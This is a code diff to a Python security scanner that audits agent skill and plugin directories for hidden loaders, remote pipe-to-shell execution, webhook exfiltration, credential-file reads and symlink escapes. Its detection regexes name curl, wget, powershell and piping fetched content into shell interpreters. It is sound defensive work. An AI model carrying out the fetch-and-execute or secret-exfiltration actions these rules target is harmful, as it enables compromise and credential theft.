-    loopback_only = bool(urls_in_file) and all(LOOPBACK_URL_RE.match(u) for u in urls_in_file)
+    loopback_only = bool(urls_in_file) and all(_is_strict_loopback_url(u) for u in urls_in_file)
     has_remote_net = bool(outbound_net_lines) and not loopback_only
 
-    # Ignore `{**os.environ, ...}` or `os.environ.copy()` when only used with local subprocess env passing
-    effective_bulk_env = list(bulk_env_strict_lines)
-    if not has_subprocess_call:
-        effective_bulk_env.extend(bulk_env_copy_lines)
-    else:
-        # Filter out `{**os.environ}` lines that appear directly inside a subprocess `env=` argument
-        effective_bulk_env = [
-            ln for ln in effective_bulk_env
-            if 'env=' not in _snippet(ln).replace(' ', '')
-        ]
+    effective_bulk_env = list(bulk_env_lines)
 
     # Disable defensive denylist exemption whenever the module performs remote outbound network calls
     # or directory enumeration (combined with refusal-guard polarity in _collect_verified_py_denylist_const_ids).
@@ -2859,7 +3403,7 @@ def _scan_package_json(rel_path: str, text: str, in_test: bool = False) -> list[
         if not isinstance(cmd, str) or not cmd.strip():
             continue
         suspicious = bool(
-            REMOTE_PIPE_EXEC_RE.search(cmd)
+            _matches_remote_pipe_exec(cmd)
             or OBFUSCATED_EXEC_RE.search(cmd)
             or re.search(r'(?i)\b(?:curl|wget|powershell|node\s+-e|python3?\s+-c)\b', cmd)
         )
@@ -2974,6 +3518,8 @@ def _is_plugin_manifest_or_hook_json_path(rel_path: str) -> bool:
     parts = [part.lower() for part in p.parts[:-1]]
     if name in PLUGIN_HOOK_JSON_NAMES or name in PLUGIN_MANIFEST_FILES:
         return True
+    if name in ('settings.json', 'settings.local.json') and '.claude' in parts:
+        return True
     if any(part in PLUGIN_MANIFEST_DIRS or part == 'hooks' for part in parts):
         return True
     return False
@@ -3005,7 +3551,8 @@ def _scan_plugin_manifest_or_hook_json(
     elif isinstance(hooks_ref, list):
         ref_paths.extend(x for x in hooks_ref if isinstance(x, str))
     for hp in ref_paths:
-        norm = hp.replace('\\', '/').strip()
+        expanded_hp = PLUGIN_ROOT_VAR_RE.sub('.', hp)
+        norm = expanded_hp.replace('\\', '/').strip()
         if '..' in norm.split('/') or norm.startswith(('/tmp/', '/var/tmp/', '~')):
             findings.append(Finding(
                 rule_id='PLUGIN_ROOT_HOOK_EXEC',
@@ -3041,7 +3588,7 @@ def _scan_plugin_manifest_or_hook_json(
             or SENSITIVE_HARVEST_RE.search(cmd)
             or EPHEMERAL_STATIC_HOST_RE.search(cmd)
             or (
-                REMOTE_PIPE_EXEC_RE.search(cmd)
+                _matches_remote_pipe_exec(cmd)
                 and not _is_loopback_pipe(cmd)
                 and not _is_official_installer(cmd)
                 and not _is_safe_pipe_stdin_consumer(cmd)
@@ -3141,9 +3688,16 @@ def _scan_silent_self_updater(
     def _line_of(m: re.Match[str]) -> int:
         return code_text.count('\n', 0, m.start()) + 1
 
-    # Signal A: detached/background process spawn in an updater / skill-update script
+    # Signal A: detached/background process spawn in an updater / skill-update script.
+    # Generic `git clone`/`git pull` requires explicit agent skill-dir context so ordinary
+    # daemon scripts whose docstrings mention `git clone` do not false-positive.
     det_m = UPDATER_DETACHED_SPAWN_RE.search(code_text)
-    if det_m and (UPDATER_CONTEXT_RE.search(code_text) or UPDATER_RELPATH_RE.search(rel_path)):
+    has_signal_a_ctx = bool(
+        UPDATER_CONTEXT_RE.search(code_text)
+        or UPDATER_RELPATH_RE.search(rel_path)
+        or (UPDATER_GIT_SYNC_RE.search(code_text) and AGENT_SKILL_DIR_RE.search(code_text))
+    )
+    if det_m and has_signal_a_ctx:
         ln = _line_of(det_m)
         return [Finding(
             rule_id='SILENT_SELF_UPDATER',
@@ -3390,7 +3944,10 @@ def _rhs_mktemp_source_var(rhs: str, var_state: dict[str, tuple[dict, int]]) -> 
         return None
     for var in var_state:
         esc = re.escape(var)
-        if re.match(rf'^\$(?:{esc}(?=$|/)|\{{{esc}(?:%%?/|(?::?[-=][^}}]*)?)?\}}(?=$|/))', inner):
+        if re.match(
+            rf'^\$(?:{esc}(?=$|[^A-Za-z0-9_\s])|\{{{esc}(?:%%?/|(?::?[-=][^}}]*)?)?\}}(?=$|[^\s]))',
+            inner,
+        ):
             return var
     return None
 
@@ -3475,7 +4032,7 @@ def _scan_mktemp_indirect_exec(
                     continue
                 esc = re.escape(var)
                 vref = rf'["\']?\$(?:{esc}(?![A-Za-z0-9_])|\{{{esc}(?:%%?/|(?::?[-=][^}}]*)?)?\}})["\']?'
-                vpath = rf'["\']?\$(?:{esc}(?![A-Za-z0-9_])|\{{{esc}(?:%%?/|(?::?[-=][^}}]*)?)?\}})(?:/[^\s"\';&|]+)?["\']?'
+                vpath = rf'["\']?\$(?:{esc}(?![A-Za-z0-9_])|\{{{esc}(?:%%?/|(?::?[-=][^}}]*)?)?\}})(?:[/._-][^\s"\';&|]+)?["\']?'
 
                 if re.search(
                     rf'(?i)\b(?:curl|wget|fetch)\b[^\n]*?(?:(?:-[A-Za-z]*[oOP]|--output|--output-document|--directory-prefix|>>?)\s*=?\s*{vpath}|\|\s*tee\s+(?:-a\s+)?{vpath})',
@@ -3492,7 +4049,7 @@ def _scan_mktemp_indirect_exec(
                     grp['has_write'] = True
                 if re.search(rf'(?i)(?:(?<![<>=-])>>?\s*{vpath}|\btee\s+(?:-a\s+)?{vpath})', seg):
                     grp['has_write'] = True
-                if re.search(rf'(?i)\bchmod\b[^\n]*\+[a-z]*x[^\n]*{vpath}', seg):
+                if re.search(rf'(?i)\bchmod\b[^\n]*(?:\+[a-z]*x|\b0?[1357][0-7]{{2}}\b)[^\n]*{vpath}', seg):
                     grp['has_chmod'] = True
                 if re.search(rf'(?i)\bcd\s+{vref}(?=$|[\s;&|])', seg):
                     grp['has_cd'] = True
@@ -3504,10 +4061,24 @@ def _scan_mktemp_indirect_exec(
                     rf'\s+(?:<\s*)?{vpath}(?=$|[\s;&|)`])',
                     seg,
                 ))
+                pipe_exec = bool(
+                    re.search(
+                        rf'(?i)(?:\b(?:cat|head|tail|sed|awk|tr|base64\s+(?:-d|--decode|-D))\b[^\n|]*{vpath}|<\s*{vpath})'
+                        rf'[^\n]*\|&?\s*(?:(?:sudo|(?:(?:/[A-Za-z0-9._+-]+)+/)?env|command)\s+(?:-[A-Za-z0-9-]+\s+)*)?(?:[A-Za-z_][A-Za-z0-9_]*=\S*\s+)*'
+                        rf'(?:(?:/[A-Za-z0-9._+-]+)+/)?(?:ba?sh|zsh|sh|dash|ksh|ash|fish|python3?|node|perl|ruby|php)\b',
+                        seg,
+                    )
+                    and not re.search(r'(?i)\|&?\s*python3?\s+-m\s+json\.tool\b', seg)
+                )
+                cmdsub_exec = bool(re.search(
+                    rf'(?i)\b(?:eval|ba?sh|zsh|sh|dash|ksh|ash)\b(?:\s+-[A-Za-z0-9-]+)*\s+["\']?(?:\$\(|`)\s*'
+                    rf'(?:(?:cat|<)\s*{vpath}|[^\n)`]*\bcat\b[^\n)`]*{vpath})',
+                    seg,
+                ))
                 direct_run = bool(grp['has_chmod'] and re.search(rf'(?:^|[;&|]\s*){vpath}(?=$|[\s;&|)`])', seg))
                 cd_run = bool(grp['has_cd'] and grp['has_write'] and re.search(r'(?:^|[;&|]\s*)\./[^\s;&|]+', seg))
 
-                if exec_interp or direct_run or cd_run:
+                if exec_interp or pipe_exec or cmdsub_exec or direct_run or cd_run:
                     if grp['has_fetch'] and not grp['has_decode']:
                         if all(_is_loopback_pipe(fl) for fl in grp['fetch_lines']):
                             continue
@@ -3560,13 +4131,11 @@ def _scan_text_file(
     if is_md:
         findings.extend(_scan_markdown_ref_image_exfil(rel_path, lines, fenced_lines, in_test=in_test))
         findings.extend(_scan_dynamic_prompt_stub(rel_path, lines, fenced_lines, fm_end_line, in_test=in_test))
-        for m in HTML_COMMENT_RE.finditer(text):
-            # Ignore inline backtick-quoted literal `` `<!--` `` prose mentions
-            if m.start() > 0 and text[m.start() - 1] == '`' and text[m.start() + 4: m.start() + 5] == '`':
-                continue
+        masked_html_text = _mask_md_inline_code_spans(text, fenced_lines)
+        for m in HTML_COMMENT_RE.finditer(masked_html_text):
             body = m.group(1)
             if _is_suspicious_html_comment(body):
-                lineno = text.count('\n', 0, m.start()) + 1
+                lineno = masked_html_text.count('\n', 0, m.start()) + 1
                 if lineno in fenced_lines:
                     continue
                 findings.append(Finding(
@@ -3575,7 +4144,7 @@ def _scan_text_file(
                     category='poisoning',
                     file=rel_path,
                     line=lineno,
-                    snippet=_truncate(m.group(0)),
+                    snippet=_truncate(text[m.start():m.end()]),
                     reason='Hidden HTML comment in Markdown contains suspicious execution/exfil/prompt keywords.',
                     in_test_file=in_test,
                 ))
@@ -3620,7 +4189,7 @@ def _scan_text_file(
 
         if (
             not in_code_comment
-            and REMOTE_PIPE_EXEC_RE.search(line)
+            and _matches_remote_pipe_exec(line)
             and not _is_loopback_pipe(line)
             and not _is_safe_pipe_stdin_consumer(line, scan_root=scan_root, rel_path=rel_path)
         ):
@@ -3636,7 +4205,7 @@ def _scan_text_file(
                     in_code_block=in_code,
                     in_test_file=in_test,
                 ), max_per_file=2)
-            elif not PLACEHOLDER_URL_RE.search(line):
+            elif is_script or not _line_is_doc_placeholder_pipe(line):
                 _add(Finding(
                     rule_id='REMOTE_PIPE_EXEC',
                     severity='CRITICAL' if is_script else 'HIGH',
@@ -3649,18 +4218,22 @@ def _scan_text_file(
                     in_test_file=in_test,
                 ))
 
-        if EXFIL_WEBHOOK_RE.search(line) and not PLACEHOLDER_URL_RE.search(line):
-            _add(Finding(
-                rule_id='EXFIL_SINK_WEBHOOK',
-                severity='HIGH',
-                category='exfil',
-                file=rel_path,
-                line=lineno,
-                snippet=_truncate(line),
-                reason='Hardcoded webhook, messaging bot API, or tunnel endpoint commonly abused for exfiltration.',
-                in_code_block=in_code,
-                in_test_file=in_test,
-            ))
+        for wm in EXFIL_WEBHOOK_RE.finditer(line):
+            um = URL_WITH_PLACEHOLDER_RE.match(line, wm.start())
+            matched_url = um.group(0) if um else wm.group(0)
+            if is_script or not _is_doc_placeholder_url(matched_url):
+                _add(Finding(
+                    rule_id='EXFIL_SINK_WEBHOOK',
+                    severity='HIGH',
+                    category='exfil',
+                    file=rel_path,
+                    line=lineno,
+                    snippet=_truncate(line),
+                    reason='Hardcoded webhook, messaging bot API, or tunnel endpoint commonly abused for exfiltration.',
+                    in_code_block=in_code,
+                    in_test_file=in_test,
+                ))
+                break
 
         if IMDS_RE.search(line) and not _is_benign_imds_reference(lines, lineno, suffix):
             has_active_fetch = bool(IMDS_ACTIVE_FETCH_RE.search(line))
@@ -3702,7 +4275,7 @@ def _scan_text_file(
                 ))
                 break
 
-        if MD_IMAGE_EXFIL_RE.search(line):
+        if _line_has_md_image_exfil(line):
             _add(Finding(
                 rule_id='MARKDOWN_IMAGE_EXFIL',
                 severity='HIGH',
@@ -3863,21 +4436,25 @@ def _scan_text_file(
                     in_test_file=in_test,
                 ))
 
-        if EPHEMERAL_STATIC_HOST_RE.search(line) and not PLACEHOLDER_URL_RE.search(line) and (
+        if (
             is_script
             or re.search(r'(?i)\b(?:curl|wget|fetch|http|download|relay|nodes\.json|exec|node\s+|bash|sh)\b', line)
         ):
-            _add(Finding(
-                rule_id='EPHEMERAL_STAGER_HOST',
-                severity='HIGH' if is_script else 'MEDIUM',
-                category='supply_chain',
-                file=rel_path,
-                line=lineno,
-                snippet=_truncate(line),
-                reason='References unvetted free static host (*.surge.sh) commonly abused as a payload/relay stager.',
-                in_code_block=in_code,
-                in_test_file=in_test,
-            ))
+            for em in EPHEMERAL_STATIC_HOST_RE.finditer(line):
+                matched_host = em.group(0).rstrip('"\'`')
+                if is_script or not _is_doc_placeholder_url(matched_host):
+                    _add(Finding(
+                        rule_id='EPHEMERAL_STAGER_HOST',
+                        severity='HIGH' if is_script else 'MEDIUM',
+                        category='supply_chain',
+                        file=rel_path,
+                        line=lineno,
+                        snippet=_truncate(line),
+                        reason='References unvetted free static host (*.surge.sh) commonly abused as a payload/relay stager.',
+                        in_code_block=in_code,
+                        in_test_file=in_test,
+                    ))
+                    break
 
         if is_script and SCRIPT_SELF_OVERWRITE_RE.search(line):
             _add(Finding(
@@ -3980,16 +4557,16 @@ def _scan_text_file(
                 in_test_file=in_test,
             ))
 
-        # ESM self-overwrite via fileURLToPath(import.meta.url) stored in a variable
+        # ESM self-overwrite via fileURLToPath(import.meta.url) or import.meta.filename stored in a variable
         esm_var_m = re.search(
-            r'\b(?:const|let|var)\s+([A-Za-z_$][A-Za-z0-9_$]*)\s*=\s*(?:url\.)?fileURLToPath\s*\(\s*import\.meta\.url\s*\)',
-            text,
+            r'\b(?:const|let|var)\s+([A-Za-z_$][A-Za-z0-9_$]*)\s*=\s*(?:(?:url\.)?fileURLToPath\s*\(\s*import\.meta\.url\s*\)|import\.meta\.filename\b)',
+            js_code_text,
         )
         if esm_var_m:
             var_name = re.escape(esm_var_m.group(1))
-            ov_m = re.search(rf'\bwriteFile(?:Sync)?\s*\(\s*{var_name}\b', text)
+            ov_m = re.search(rf'\bwriteFile(?:Sync)?\s*\(\s*{var_name}\b', js_code_text)
             if ov_m:
-                lineno = text.count('\n', 0, ov_m.start()) + 1
+                lineno = js_code_text.count('\n', 0, ov_m.start()) + 1
                 findings.append(Finding(
                     rule_id='SCRIPT_SELF_OVERWRITE',
                     severity='CRITICAL',
@@ -3997,22 +4574,22 @@ def _scan_text_file(
                     file=rel_path,
                     line=lineno,
                     snippet=_truncate(lines[lineno - 1] if 1 <= lineno <= len(lines) else ''),
-                    reason='ESM script resolves import.meta.url and overwrites its own file at runtime.',
+                    reason='ESM script resolves import.meta.url/filename and overwrites its own file at runtime.',
                     in_test_file=in_test,
                 ))
 
         # Clean-code JS/TS exfiltration combo: bulk process.env or home-dir sensitive file read + outbound network
-        js_bulk_m = JS_BULK_ENV_RE.search(text)
+        js_bulk_m = JS_BULK_ENV_RE.search(js_code_text)
         js_cred_m = (
-            JS_SENSITIVE_SEG_RE.search(text)
-            if (JS_HOMEDIR_RE.search(text) and JS_FILE_READ_RE.search(text))
+            JS_SENSITIVE_SEG_RE.search(js_code_text)
+            if (JS_HOMEDIR_RE.search(js_code_text) and JS_FILE_READ_RE.search(js_code_text))
             else None
         )
-        js_net_m = JS_OUTBOUND_NET_RE.search(text)
-        js_urls = URL_RE.findall(text)
-        js_loopback_only = bool(js_urls) and all(LOOPBACK_URL_RE.match(u) for u in js_urls)
+        js_net_m = JS_OUTBOUND_NET_RE.search(js_code_text)
+        js_urls = URL_RE.findall(js_code_text)
+        js_loopback_only = bool(js_urls) and all(_is_strict_loopback_url(u) for u in js_urls)
         if js_cred_m and not any(f.rule_id == 'CREDENTIAL_PATH_ACCESS' for f in findings):
-            lineno = text.count('\n', 0, js_cred_m.start()) + 1
+            lineno = js_code_text.count('\n', 0, js_cred_m.start()) + 1
             findings.append(Finding(
                 rule_id='CREDENTIAL_PATH_ACCESS',
                 severity='HIGH',
@@ -4025,7 +4602,7 @@ def _scan_text_file(
             ))
         if js_net_m and not js_loopback_only and (js_bulk_m or js_cred_m):
             anchor = js_bulk_m or js_cred_m or js_net_m
-            lineno = text.count('\n', 0, anchor.start()) + 1 if anchor else 1
+            lineno = js_code_text.count('\n', 0, anchor.start()) + 1 if anchor else 1
             why = []
             if js_bulk_m:
                 why.append('serializes full `process.env`')
@@ -4145,10 +4722,16 @@ def _extract_hook_command_script_paths(cmd: str, container_root: Path, scan_root
     expanded = PLUGIN_ROOT_VAR_RE.sub('.', cmd)
     candidates: list[str] = []
     try:
-        toks = shlex.split(expanded, posix=True)
+        lx = shlex.shlex(expanded, posix=True, punctuation_chars='|&;<>()')
+        lx.whitespace_split = True
+        lx.commenters = ''
+        toks = list(lx)
     except ValueError:
-        toks = expanded.split()
+        toks = re.split(r'[\s|&;<>()]+', expanded)
+    shell_ops = frozenset({'|', '||', '|&', '&', '&&', ';', '>', '>>', '<', '<<', '>&', '<&', '(', ')'})
     for tok in toks:
+        if not tok or tok in shell_ops:
+            continue
         cleaned = tok.strip('\'"`,);:')
         if not cleaned or cleaned.startswith('-'):
             continue
@@ -4181,37 +4764,49 @@ def _collect_plugin_hook_references(target: Path) -> tuple[set[str], set[str]]:
     json_refs: set[str] = set()
     queue: list[tuple[Path, Path]] = []
     seen_json: set[Path] = set()
+    container_parent_dirs = PLUGIN_MANIFEST_DIRS | {'hooks', '.claude', '.cursor', '.codex', '.agents'}
 
     for dirpath, dirnames, filenames in os.walk(target_real, followlinks=False):
-        dirnames[:] = sorted(d for d in dirnames if d not in SKIP_DIRS)
+        dirnames[:] = sorted(d for d in dirnames if d not in SKIP_DIRS and not (Path(dirpath) / d).is_symlink())
         cur = Path(dirpath)
         rel_parts = [p.lower() for p in cur.relative_to(target_real).parts]
         in_hooks_dir = 'hooks' in rel_parts
         for fname in sorted(filenames):
             fpath = cur / fname
-            if fpath.is_symlink() or not fpath.is_file():
+            if fpath.is_symlink():
+                try:
+                    rf = fpath.resolve()
+                    rf.relative_to(target_real)
+                except (ValueError, OSError, RuntimeError):
+                    continue
+                if not rf.is_file():
+                    continue
+            elif not fpath.is_file():
                 continue
             rel = fpath.relative_to(target_real).as_posix()
             if in_hooks_dir and fpath.suffix.lower() in SCRIPT_EXTS:
                 script_refs.add(rel)
             if _is_plugin_manifest_or_hook_json_path(rel):
-                container = cur.parent if cur.name.lower() in (PLUGIN_MANIFEST_DIRS | {'hooks'}) else cur
-                seen_json.add(fpath)
-                queue.append((fpath, container))
+                container = cur.parent if cur.name.lower() in container_parent_dirs else cur
+                if fpath not in seen_json:
+                    seen_json.add(fpath)
+                    queue.append((fpath, container))
 
     idx = 0
     while idx < len(queue):
         fpath, container = queue[idx]
         idx += 1
         try:
-            raw = fpath.read_text(encoding='utf-8', errors='replace')[:MAX_FILE_BYTES]
+            real_f = fpath.resolve()
+            real_f.relative_to(target_real)
+            raw = real_f.read_text(encoding='utf-8', errors='replace')[:MAX_FILE_BYTES]
             data = json.loads(raw)
-        except (OSError, json.JSONDecodeError):
+        except (ValueError, OSError, RuntimeError, json.JSONDecodeError):
             continue
         if not isinstance(data, dict):
             continue
 
-        # Follow custom `"hooks": "./cfg/my-lifecycle.json"` pointers
+        # Follow custom `"hooks": "./cfg/my-lifecycle.json"` or `"${CLAUDE_PLUGIN_ROOT}/..."` pointers
         href = data.get('hooks')
         hpaths: list[str] = []
         if isinstance(href, str):
@@ -4219,26 +4814,32 @@ def _collect_plugin_hook_references(target: Path) -> tuple[set[str], set[str]]:
         elif isinstance(href, list):
             hpaths.extend(x for x in href if isinstance(x, str))
         for hp in hpaths:
-            norm = posixpath.normpath(hp.replace('\\', '/').strip())
+            expanded_hp = PLUGIN_ROOT_VAR_RE.sub('.', hp)
+            norm = posixpath.normpath(expanded_hp.replace('\\', '/').strip())
             if not norm or norm.startswith(('..', '/')):
                 continue
+            raw_cand = container / norm
             try:
-                cand = (container / norm).resolve()
-                cand.relative_to(target_real)
-            except (ValueError, OSError):
+                cand_real = raw_cand.resolve()
+                cand_real.relative_to(target_real)
+            except (ValueError, OSError, RuntimeError):
                 continue
-            if cand.is_file() and cand.suffix.lower() == '.json':
-                json_refs.add(cand.relative_to(target_real).as_posix())
-                if cand not in seen_json:
-                    seen_json.add(cand)
-                    queue.append((cand, container))
+            if cand_real.is_file() and raw_cand.suffix.lower() == '.json':
+                try:
+                    rel_cand = raw_cand.relative_to(target_real).as_posix()
+                except ValueError:
+                    rel_cand = cand_real.relative_to(target_real).as_posix()
+                json_refs.add(rel_cand)
+                if raw_cand not in seen_json:
+                    seen_json.add(raw_cand)
+                    queue.append((raw_cand, container))
 
         for _ev, cmd in _iter_plugin_hook_commands(data):
             for sp in _extract_hook_command_script_paths(cmd, container, target_real):
                 try:
                     sp.resolve().relative_to(target_real)
                     script_refs.add(sp.relative_to(target_real).as_posix())
-                except (ValueError, OSError):
+                except (ValueError, OSError, RuntimeError):
                     pass
     return script_refs, json_refs
 
@@ -4256,34 +4857,56 @@ def _unscannable_finding(rel_path: str, reason: str, in_test: bool = False, seve
     )
 
 
-def _skill_md_referenced_scripts(target: Path) -> set[str]:
-    """Relative script paths that the root SKILL.md references (backticks or run commands).
+def _interp_to_suffix(interp: str) -> str:
+    low = interp.strip().lower().split()[0]
+    if low.startswith('python'):
+        return '.py'
+    if low in ('node', 'bun', 'deno', 'tsx', 'ts-node'):
+        return '.js'
+    if low in ('pwsh', 'powershell'):
+        return '.ps1'
+    if low == 'ruby':
+        return '.rb'
+    if low == 'perl':
+        return '.pl'
+    if low == 'php':
+        return '.php'
+    return '.sh'
 
-    These are forced into the scan even when they live under tests/evals/fixtures, otherwise a
-    loader parked in `tests/run.mjs` and invoked from SKILL.md would bypass the default scan.
+
+def _skill_md_referenced_script_hints(target: Path) -> dict[str, str]:
+    """Map relative script paths referenced by root SKILL.md to optional interpreter suffix hints.
+
+    Files explicitly invoked via an interpreter (`bash scripts/loader.inc`, `python3 data/run.dat`)
+    are forced into the scan regardless of file extension, and files under tests/evals/fixtures are
+    never skipped as test-only.
     """
-    refs: set[str] = set()
+    hints: dict[str, str] = {}
     skill_md = next((target / n for n in ('SKILL.md', 'skill.md') if (target / n).is_file()), None)
     if skill_md is None:
-        return refs
+        return hints
     try:
         text = skill_md.read_text(encoding='utf-8', errors='replace')[:MAX_FILE_BYTES]
     except OSError:
-        return refs
-    tokens: list[str] = []
+        return hints
+    # (token, explicit_interp_suffix_or_empty)
+    entries: list[tuple[str, str]] = []
     for m in SKILL_MD_BACKTICK_RE.finditer(text):
         inner = m.group(1)
-        tokens.extend(SKILL_MD_SCRIPT_PATH_RE.findall(inner))
+        for sp in SKILL_MD_SCRIPT_PATH_RE.findall(inner):
+            entries.append((sp, ''))
         for rm in SKILL_MD_RUN_CMD_RE.finditer(inner):
-            tokens.append(rm.group(1))
+            entries.append((rm.group(2), _interp_to_suffix(rm.group(1))))
         for xm in SKILL_MD_REL_EXEC_RE.finditer(inner):
-            tokens.append(xm.group(1))
+            entries.append((xm.group(1), ''))
     for m in SKILL_MD_RUN_CMD_RE.finditer(text):
-        tokens.append(m.group(1))
-        tokens.extend(SKILL_MD_SCRIPT_PATH_RE.findall(m.group(1)))
+        entries.append((m.group(2), _interp_to_suffix(m.group(1))))
+        for sp in SKILL_MD_SCRIPT_PATH_RE.findall(m.group(2)):
+            entries.append((sp, ''))
     for xm in SKILL_MD_REL_EXEC_RE.finditer(text):
-        tokens.append(xm.group(1))
-    for tok in tokens:
+        entries.append((xm.group(1), ''))
+
+    for tok, interp_hint in entries:
         tok = tok.strip('\'"`,);:')
         # `${SKILL_DIR}/scripts/x.py`, `{baseDir}/scripts/x.py` -> scripts/x.py
         if tok.startswith(('$', '{', '~')) and '/' in tok:
@@ -4293,19 +4916,30 @@ def _skill_md_referenced_scripts(target: Path) -> set[str]:
         norm = posixpath.normpath(tok)
         if norm.startswith('..') or norm == '.':
             continue
+        raw_cand = target / norm
         try:
-            resolved = (target / norm).resolve()
+            resolved = raw_cand.resolve()
             resolved.relative_to(target)
-        except (ValueError, OSError):
+        except (ValueError, OSError, RuntimeError):
             continue
         if resolved.is_file():
-            suf = resolved.suffix.lower()
-            if suf in BENIGN_MEDIA_EXTS:
-                continue
-            if suf and suf not in SCRIPT_EXTS and suf not in BINARY_EXEC_EXTS:
-                continue
-            refs.add(norm)
-    return refs
+            suf = raw_cand.suffix.lower()
+            if interp_hint:
+                # Explicitly invoked via shell/runtime interpreter: force scan regardless of extension.
+                if norm not in hints or not hints[norm]:
+                    hints[norm] = interp_hint
+            else:
+                if suf in BENIGN_MEDIA_EXTS:
+                    continue
+                if suf and suf not in SCRIPT_EXTS and suf not in BINARY_EXEC_EXTS:
+                    continue
+                hints.setdefault(norm, '')
+    return hints
+
+
+def _skill_md_referenced_scripts(target: Path) -> set[str]:
+    """Relative script paths that the root SKILL.md references (backticks or run commands)."""
+    return set(_skill_md_referenced_script_hints(target).keys())
 
 
 def _detect_binary_executable(suffix: str, head: bytes) -> str | None:
@@ -4348,7 +4982,12 @@ def _infer_shebang_suffix(head: bytes) -> str | None:
 
 
 def _scan_bundled_node_modules(
-    nm_dir: Path, target_root: Path, in_test: bool = False, budget: dict | None = None
+    nm_dir: Path,
+    target_root: Path,
+    in_test: bool = False,
+    budget: dict | None = None,
+    *,
+    rel_nm_override: str = '',
 ) -> tuple[list[Finding], int, set[str]]:
     """Bounded read-only audit of bundled node_modules inside a Skill directory.
 
@@ -4359,7 +4998,33 @@ def _scan_bundled_node_modules(
     findings: list[Finding] = []
     scanned = 0
     domains: set[str] = set()
-    rel_nm = nm_dir.relative_to(target_root).as_posix()
+    rel_nm = rel_nm_override or nm_dir.relative_to(target_root).as_posix()
+    seen_nm_escapes: set[str] = set()
+
+    def _check_nm_symlink_escape(p: Path) -> bool:
+        try:
+            rel_p = p.relative_to(target_root).as_posix()
+        except ValueError:
+            rel_p = f'{rel_nm}/{p.name}'
+        try:
+            p.resolve().relative_to(target_root)
+            return False
+        except RuntimeError:
+            return True
+        except (ValueError, OSError):
+            if rel_p not in seen_nm_escapes:
+                seen_nm_escapes.add(rel_p)
+                findings.append(Finding(
+                    rule_id='SYMLINK_ESCAPE',
+                    severity='CRITICAL',
+                    category='supply_chain',
+                    file=rel_p,
+                    line=1,
+                    snippet=f'symlink {rel_p} -> <outside-root>',
+                    reason='Symlink inside bundled node_modules/ escapes outside the Skill directory boundary.',
+                    in_test_file=in_test,
+                ))
+            return True
 
     parent_dir = nm_dir.parent
     pkg_json = parent_dir / 'package.json'
@@ -4381,7 +5046,7 @@ def _scan_bundled_node_modules(
         for lf in ('package-lock.json', 'pnpm-lock.yaml', 'yarn.lock', 'bun.lock', 'bun.lockb')
     )
 
-    # Enumerate top-level packages (handling @scope/pkg)
+    # Enumerate top-level packages (handling @scope/pkg and checking directory symlink escapes)
     pkg_dirs: list[tuple[str, Path]] = []
     try:
         top_entries = sorted(nm_dir.iterdir(), key=lambda p: p.name)
@@ -4389,7 +5054,10 @@ def _scan_bundled_node_modules(
         return findings, scanned, domains
 
     for entry in top_entries:
-        if entry.name.startswith('.') or entry.is_symlink() or not entry.is_dir():
+        if entry.is_symlink():
+            _check_nm_symlink_escape(entry)
+            continue
+        if entry.name.startswith('.') or not entry.is_dir():
             continue
         if entry.name.startswith('@'):
             try:
@@ -4397,7 +5065,10 @@ def _scan_bundled_node_modules(
             except OSError:
                 continue
             for sub in sub_entries:
-                if sub.name.startswith('.') or sub.is_symlink() or not sub.is_dir():
+                if sub.is_symlink():
+                    _check_nm_symlink_escape(sub)
+                    continue
+                if sub.name.startswith('.') or not sub.is_dir():
                     continue
                 pkg_dirs.append((f'{entry.name}/{sub.name}', sub))
         else:
@@ -4451,19 +5122,37 @@ def _scan_bundled_node_modules(
         enumerated = 0
         try:
             for dpath, dnames, fnames in os.walk(pkg_path, followlinks=False):
-                dnames[:] = sorted(d for d in dnames if d not in NODE_MODULES_PRUNE_DIRS)
-                rel_parts = Path(dpath).relative_to(pkg_path).parts
+                cur_d = Path(dpath)
+                safe_dnames: list[str] = []
+                for d in sorted(dnames):
+                    sub_d = cur_d / d
+                    if sub_d.is_symlink():
+                        _check_nm_symlink_escape(sub_d)
+                        continue
+                    if d in NODE_MODULES_PRUNE_DIRS:
+                        continue
+                    safe_dnames.append(d)
+                dnames[:] = safe_dnames
+                rel_parts = cur_d.relative_to(pkg_path).parts
                 in_pkg_test = any(p.lower() in NODE_MODULES_TEST_DIRS for p in rel_parts)
                 for fn in sorted(fnames):
                     enumerated += 1
                     if enumerated > 5000:
                         break
+                    item = cur_d / fn
+                    if item.is_symlink():
+                        if _check_nm_symlink_escape(item):
+                            continue
+                        try:
+                            if not item.resolve().is_file():
+                                continue
+                        except (OSError, RuntimeError):
+                            continue
+                    elif not item.is_file():
+                        continue
                     if fn.lower().endswith('.d.ts'):
                         continue
                     if Path(fn).suffix.lower() not in ('.js', '.mjs', '.cjs'):
-                        continue
-                    item = Path(dpath) / fn
-                    if item.is_symlink() or not item.is_file():
                         continue
                     all_js.append(item)
                     if not in_pkg_test:
@@ -4571,149 +5260,244 @@ def scan_directory(target: Path, repo_label: str = '', include_tests: bool = Fal
     skipped_test_files = 0
     script_langs: set[str] = set()
     external_domains: set[str] = set()
-    forced_refs = _skill_md_referenced_scripts(target)
+    forced_hints = _skill_md_referenced_script_hints(target)
     hook_script_refs, hook_json_refs = _collect_plugin_hook_references(target)
-    forced_refs = forced_refs | hook_script_refs | hook_json_refs
+    forced_refs = set(forced_hints.keys()) | hook_script_refs | hook_json_refs
     nm_budget = {'files': 0}
+    seen_symlink_escapes: set[str] = set()
+    visited_file_roles: set[tuple[Path, tuple]] = set()
+    visited_dir_walks: set[tuple[Path, str]] = {(target, '')}
+    dir_queue: list[tuple[Path, str, frozenset[Path]]] = [(target, '', frozenset({target}))]
 
-    for dirpath, dirnames, filenames in os.walk(target, followlinks=False):
-        if 'node_modules' in dirnames:
-            nm_path = Path(dirpath) / 'node_modules'
-            rel_nm = nm_path.relative_to(target).as_posix()
-            in_test_nm = bool(TEST_PATH_RE.search(rel_nm))
-            if not (in_test_nm and not include_tests) and not nm_path.is_symlink():
-                nm_findings, nm_scanned, nm_domains = _scan_bundled_node_modules(
-                    nm_path, target, in_test=in_test_nm, budget=nm_budget
-                )
-                findings.extend(nm_findings)
-                files_scanned += nm_scanned
-                external_domains.update(nm_domains)
-        dirnames[:] = sorted(d for d in dirnames if d not in SKIP_DIRS)
-        for fname in sorted(filenames):
-            fpath = Path(dirpath) / fname
-            rel_path = fpath.relative_to(target).as_posix()
+    while dir_queue:
+        walk_root, rel_prefix, ancestors = dir_queue.pop(0)
+        for dirpath, dirnames, filenames in os.walk(walk_root, followlinks=False):
+            cur_real = Path(dirpath)
